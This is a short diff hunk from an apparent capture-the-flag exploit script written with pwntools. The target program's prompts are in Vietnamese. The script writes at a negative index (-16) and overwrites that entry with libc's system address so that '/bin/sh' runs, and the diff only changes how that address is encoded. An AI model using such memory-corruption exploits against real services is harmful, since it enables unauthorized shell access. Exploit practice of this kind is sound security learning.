@@ -118,7 +118,7 @@ p.sendlineafter(b'loi nhan: ',b'/bin/sh\0')
 p.sendlineafter(b'lua chon> ',b'1')
 p.sendlineafter(b'vi tri: ', b'-16')
 print(hex(libc.sym['system']))
-p.sendlineafter(b'gia tri: ', p64(libc.sym['system']))
+p.sendlineafter(b'gia tri: ', hex(libc.sym['system']).encode())
 
 p.sendlineafter(b'lua chon> ',b'4')
 
